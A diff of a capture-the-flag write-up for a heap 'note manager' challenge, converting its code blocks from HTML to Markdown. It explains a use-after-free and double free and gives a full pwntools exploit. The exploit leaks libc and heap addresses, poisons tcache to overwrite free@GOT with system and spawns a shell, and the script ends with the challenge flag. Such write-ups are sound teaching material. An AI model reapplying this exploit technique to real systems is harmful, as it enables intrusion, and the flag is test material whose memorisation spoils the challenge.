@@ -28,11 +28,11 @@ Menu: `1 Add note`, `2 Edit note`, `3 Show note`, `4 Delete note`,
 
 Global slot table, stride `0x18`, eight entries:
 
-<div class="code">
-<pre><code>0x4040c0  ptr   (8 bytes)
+```text
+0x4040c0  ptr   (8 bytes)
 0x4040c8  size  (8 bytes)
-0x4040d0  used  (4 bytes, 1 after add)</code></pre>
-</div>
+0x4040d0  used  (4 bytes, 1 after add)
+```
 
 Index validation rejects `< 0` and `> 7`. Add accepts `0x10 <= size <= 0x500`,
 calls `malloc(size)`, stores ptr/size, sets `used = 1`, then
@@ -40,12 +40,12 @@ calls `malloc(size)`, stores ptr/size, sets `used = 1`, then
 
 ## 2. Program Analysis
 
-<div class="code">
-<pre><code>add     malloc(size); read(0, ptr, size)
+```c
+add     malloc(size); read(0, ptr, size)
 edit    read(0, ptr, size)          // uses the stored size
 show    write(1, ptr, size)
-delete  free(ptr)                   // nothing else</code></pre>
-</div>
+delete  free(ptr)                   // nothing else
+```
 
 Because `delete` never clears the slot, a freed chunk remains reachable:
 `edit` and `show` still work on it, and `delete` can free it again. There is
@@ -56,10 +56,10 @@ in the lifetime management.
 
 `FUN_0040180b` (delete) is:
 
-<div class="code">
-<pre><code>call free([0x4040c0 + idx*0x18])
-puts("Deleted.")</code></pre>
-</div>
+```asm
+call free([0x4040c0 + idx*0x18])
+puts("Deleted.")
+```
 
 No `used = 0`, no `ptr = NULL`. Consequences:
 
@@ -101,157 +101,156 @@ key.
 
 Menu wrappers:
 
-<div class="code">
-<pre><code><span class="k">def</span> add(idx, size, data):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'1'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())
-    sla(b<span class="s">'Size: '</span>, str(size).encode())
-    sa(b<span class="s">'Content: '</span>, data)
-<!-- -->
-<span class="k">def</span> edit(idx, data):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'2'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())
-    sa(b<span class="s">'Content: '</span>, data)
-<!-- -->
-<span class="k">def</span> show(idx, size=<span class="k">None</span>):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'3'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())
-    io.recvuntil(b<span class="s">'Content: '</span>)
-    <span class="k">return</span> io.recvn(size) <span class="k">if</span> size <span class="k">else</span> io.recvuntil(b<span class="s">'\n'</span>, drop=<span class="k">True</span>)
-<!-- -->
-<span class="k">def</span> delete(idx):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'4'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())</code></pre>
-</div>
+```python
+def add(idx, size, data):
+    sla(b'> ', b'1')
+    sla(b'Index: ', str(idx).encode())
+    sla(b'Size: ', str(size).encode())
+    sa(b'Content: ', data)
+
+def edit(idx, data):
+    sla(b'> ', b'2')
+    sla(b'Index: ', str(idx).encode())
+    sa(b'Content: ', data)
+
+def show(idx, size=None):
+    sla(b'> ', b'3')
+    sla(b'Index: ', str(idx).encode())
+    io.recvuntil(b'Content: ')
+    return io.recvn(size) if size else io.recvuntil(b'\n', drop=True)
+
+def delete(idx):
+    sla(b'> ', b'4')
+    sla(b'Index: ', str(idx).encode())
+```
 
 Content is sent with `sa` (no newline) because the program uses `read`, not
 `fgets`; a trailing newline would become part of the note.
 
 Heap and libc leaks, then poison:
 
-<div class="code">
-<pre><code>add(<span class="n">0</span>, <span class="n">0x500</span>, b<span class="s">'A'</span> * <span class="n">0x80</span>)
-add(<span class="n">1</span>, <span class="n">0x80</span>, b<span class="s">'B'</span> * <span class="n">8</span>)
-add(<span class="n">2</span>, <span class="n">0x80</span>, b<span class="s">'B'</span> * <span class="n">8</span>)
-add(<span class="n">3</span>, <span class="n">0x80</span>, b<span class="s">'B'</span> * <span class="n">8</span>)
-<!-- -->
-delete(<span class="n">0</span>)
-libc.address = u64(show(<span class="n">0</span>)[:<span class="n">8</span>].ljust(<span class="n">8</span>, b<span class="s">'\x00'</span>)) - <span class="n">0x204b20</span>
-<!-- -->
-delete(<span class="n">2</span>)
-delete(<span class="n">1</span>)
-heap = u64(show(<span class="n">2</span>)[:<span class="n">8</span>].ljust(<span class="n">8</span>, b<span class="s">'\x00'</span>)) &lt;&lt; <span class="n">12</span>
-<!-- -->
-edit(<span class="n">1</span>, p64((heap &gt;&gt; <span class="n">12</span>) ^ elf.got[<span class="s">'free'</span>]))
-add(<span class="n">4</span>, <span class="n">0x80</span>, b<span class="s">'/bin/sh\x00'</span>)
-add(<span class="n">5</span>, <span class="n">0x80</span>, p64(libc.sym[<span class="s">'system'</span>]))
-delete(<span class="n">4</span>)</code></pre>
-</div>
+```python
+add(0, 0x500, b'A' * 0x80)
+add(1, 0x80, b'B' * 8)
+add(2, 0x80, b'B' * 8)
+add(3, 0x80, b'B' * 8)
+
+delete(0)
+libc.address = u64(show(0)[:8].ljust(8, b'\x00')) - 0x204b20
+
+delete(2)
+delete(1)
+heap = u64(show(2)[:8].ljust(8, b'\x00')) << 12
+
+edit(1, p64((heap >> 12) ^ elf.got['free']))
+add(4, 0x80, b'/bin/sh\x00')
+add(5, 0x80, p64(libc.sym['system']))
+delete(4)
+```
 
 ## 6. Final Exploit
 
-<div class="code">
-  <div class="code-cap">exploit.py</div>
-<pre><code><span class="k">from</span> pwn <span class="k">import</span> *
-<!-- -->
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], sys.argv[<span class="n">2</span>], *a, **kw)
-    <span class="k">else</span>:
-        <span class="k">return</span> process([exe] + argv, *a, **kw)
-<!-- -->
-gdbscript = <span class="s">'''
+```python title="exploit.py"
+from pwn import *
+
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], sys.argv[2], *a, **kw)
+    else:
+        return process([exe] + argv, *a, **kw)
+
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
-<!-- -->
-exe = <span class="s">'./note_manager_patched'</span>
-elf = context.binary = ELF(exe, checksec=<span class="k">False</span>)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'debug'</span>
-<!-- -->
-<span class="k">def</span> logleak(name, val):  log.success(name+<span class="s">' = %#x'</span> % val)
-<span class="k">def</span> loglibc(): log.success(<span class="s">'libc addr = %#x'</span> % libc.address)
-<span class="k">def</span> logbase(): log.success(<span class="s">'pie addr = %#x'</span> % elf.address)
-<span class="k">def</span> sa(delim,data): <span class="k">return</span> io.sendafter(delim,data)
-<span class="k">def</span> sla(delim,line): <span class="k">return</span> io.sendlineafter(delim,line)
-<span class="k">def</span> sl(line): <span class="k">return</span> io.sendline(line)
-<span class="k">def</span> mangle(heap_base, ptr):<span class="k">return</span> (heap_base &gt;&gt; <span class="n">12</span>) ^ ptr
-<span class="k">def</span> demangle(mangled_ptr, heap_base):<span class="k">return</span> (heap_base &gt;&gt; <span class="n">12</span>) ^ mangled_ptr
-<!-- -->
-<span class="c"># ===========================================================</span>
-<span class="c">#                    EXPLOIT GOES HERE</span>
-<span class="c"># ===========================================================</span>
-<!-- -->
-<span class="c"># Lib-C library, can use pwninit/patchelf to patch binary</span>
-libc = ELF(<span class="s">"./libc.so.6"</span>)
-ld = ELF(<span class="s">"./ld-linux-x86-64.so.2"</span>)
-<!-- -->
-offset = <span class="n">72</span>
-<!-- -->
+'''.format(**locals())
+
+exe = './note_manager_patched'
+elf = context.binary = ELF(exe, checksec=False)
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'debug'
+
+def logleak(name, val):  log.success(name+' = %#x' % val)
+def loglibc(): log.success('libc addr = %#x' % libc.address)
+def logbase(): log.success('pie addr = %#x' % elf.address)
+def sa(delim,data): return io.sendafter(delim,data)
+def sla(delim,line): return io.sendlineafter(delim,line)
+def sl(line): return io.sendline(line)
+def mangle(heap_base, ptr):return (heap_base >> 12) ^ ptr
+def demangle(mangled_ptr, heap_base):return (heap_base >> 12) ^ mangled_ptr
+
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
+
+# Lib-C library, can use pwninit/patchelf to patch binary
+libc = ELF("./libc.so.6")
+ld = ELF("./ld-linux-x86-64.so.2")
+
+offset = 72
+
 io = start()
-<!-- -->
-<span class="k">def</span> add(idx, size, data):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'1'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())
-    sla(b<span class="s">'Size: '</span>, str(size).encode())
-    sa(b<span class="s">'Content: '</span>, data)
-<!-- -->
-<span class="k">def</span> edit(idx, data):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'2'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())
-    sa(b<span class="s">'Content: '</span>, data)
-<!-- -->
-<span class="k">def</span> show(idx, size=<span class="k">None</span>):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'3'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())
-    io.recvuntil(b<span class="s">'Content: '</span>)
-    <span class="k">if</span> size <span class="k">is</span> <span class="k">None</span>:
-        <span class="k">return</span> io.recvuntil(b<span class="s">'\n'</span>, drop=<span class="k">True</span>)
-    <span class="k">return</span> io.recvn(size)
-<!-- -->
-<span class="k">def</span> delete(idx):
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'4'</span>)
-    sla(b<span class="s">'Index: '</span>, str(idx).encode())
-<!-- -->
-<span class="k">def</span> quit():
-    sla(b<span class="s">'&gt; '</span>, b<span class="s">'5'</span>)
-<!-- -->
-add(<span class="n">0</span>, <span class="n">0x500</span>, b<span class="s">'A'</span>*<span class="n">0x80</span>)
-add(<span class="n">1</span>,<span class="n">0x80</span>, b<span class="s">'B'</span>*<span class="n">0x8</span>)
-add(<span class="n">2</span>,<span class="n">0x80</span>, b<span class="s">'B'</span>*<span class="n">0x8</span>)
-add(<span class="n">3</span>,<span class="n">0x80</span>, b<span class="s">'B'</span>*<span class="n">0x8</span>)
-delete(<span class="n">0</span>)
-<!-- -->
-leak = show(<span class="n">0</span>)[<span class="n">0</span>:<span class="n">8</span>]
-leak = u64(leak.ljust(<span class="n">8</span>, b<span class="s">'\x00'</span>))
-libc.address = leak - <span class="n">0x204b20</span>
-logleak(<span class="s">"leak"</span>, leak)
+
+def add(idx, size, data):
+    sla(b'> ', b'1')
+    sla(b'Index: ', str(idx).encode())
+    sla(b'Size: ', str(size).encode())
+    sa(b'Content: ', data)
+
+def edit(idx, data):
+    sla(b'> ', b'2')
+    sla(b'Index: ', str(idx).encode())
+    sa(b'Content: ', data)
+
+def show(idx, size=None):
+    sla(b'> ', b'3')
+    sla(b'Index: ', str(idx).encode())
+    io.recvuntil(b'Content: ')
+    if size is None:
+        return io.recvuntil(b'\n', drop=True)
+    return io.recvn(size)
+
+def delete(idx):
+    sla(b'> ', b'4')
+    sla(b'Index: ', str(idx).encode())
+
+def quit():
+    sla(b'> ', b'5')
+
+add(0, 0x500, b'A'*0x80)
+add(1,0x80, b'B'*0x8)
+add(2,0x80, b'B'*0x8)
+add(3,0x80, b'B'*0x8)
+delete(0)
+
+leak = show(0)[0:8]
+leak = u64(leak.ljust(8, b'\x00'))
+libc.address = leak - 0x204b20
+logleak("leak", leak)
 loglibc()
-<!-- -->
-delete(<span class="n">2</span>)
-delete(<span class="n">1</span>)
-heap_leak = show(<span class="n">2</span>)[<span class="n">0</span>:<span class="n">8</span>]
-heap_leak = u64(heap_leak.ljust(<span class="n">8</span>, b<span class="s">'\x00'</span>)) &lt;&lt; <span class="n">12</span>
-logleak(<span class="s">"heap_leak"</span>, heap_leak)
-<!-- -->
-system = libc.sym[<span class="s">'system'</span>]
-binsh = next(libc.search(b<span class="s">'/bin/sh\x00'</span>))
-got_puts = elf.got[<span class="s">'free'</span>]
-edit(<span class="n">1</span>, p64(mangle(heap_leak,got_puts)))
-<!-- -->
-add(<span class="n">4</span>,<span class="n">0x80</span>, b<span class="s">'/bin/sh\x00'</span>)
-add(<span class="n">5</span>,<span class="n">0x80</span>, p64(system))
-delete(<span class="n">4</span>)
-<!-- -->
-<!-- -->
+
+delete(2)
+delete(1)
+heap_leak = show(2)[0:8]
+heap_leak = u64(heap_leak.ljust(8, b'\x00')) << 12
+logleak("heap_leak", heap_leak)
+
+system = libc.sym['system']
+binsh = next(libc.search(b'/bin/sh\x00'))
+got_puts = elf.got['free']
+edit(1, p64(mangle(heap_leak,got_puts)))
+
+add(4,0x80, b'/bin/sh\x00')
+add(5,0x80, p64(system))
+delete(4)
+
+
 io.interactive()
-<span class="c">#NVR{st1cky_n0tes_4r3_d4ng3r0us}</span></code></pre>
-</div>
+#NVR{st1cky_n0tes_4r3_d4ng3r0us}
+```
 
 ## 7. Conclusion
 
